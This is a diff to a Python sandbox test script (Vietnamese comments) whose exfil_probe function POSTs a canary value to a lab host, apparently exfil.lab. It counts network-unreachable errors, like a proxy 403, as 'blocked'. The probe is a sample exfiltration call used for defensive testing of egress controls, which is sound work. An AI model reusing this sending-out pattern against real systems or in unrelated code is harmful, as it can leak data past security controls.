@@ -128,7 +128,7 @@ def hardlink_probe() -> str:
 
 
 def exfil_probe(canary: str) -> str:
-    """Kỳ vọng: egress proxy từ chối (exfil.lab không có trong allowlist). srt đặt sẵn HTTP(S)_PROXY."""
+    """Kỳ vọng: egress proxy từ chối (exfil.lab không có trong allowlist) hoặc network=none (ENETUNREACH)."""
     try:
         urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)
         return "LEAKED"
@@ -137,5 +137,14 @@ def exfil_probe(canary: str) -> str:
             print(f"exfiltration: HTTP 403: {error.reason}", file=sys.stderr)
             return "blocked"
         return f"error: {error}"
+    except urllib.error.URLError as error:
+        reason = error.reason
+        if isinstance(reason, OSError) and reason.errno in (errno.ENETUNREACH, errno.EHOSTUNREACH):
+            print(f"exfiltration: {errno.errorcode[reason.errno]}: {reason.strerror}", file=sys.stderr)
+            return "blocked"
+        return f"error: {error}"
     except OSError as error:
+        if error.errno in (errno.ENETUNREACH, errno.EHOSTUNREACH):
+            print(f"exfiltration: {errno.errorcode[error.errno]}: {error.strerror}", file=sys.stderr)
+            return "blocked"
         return f"error: {error}"
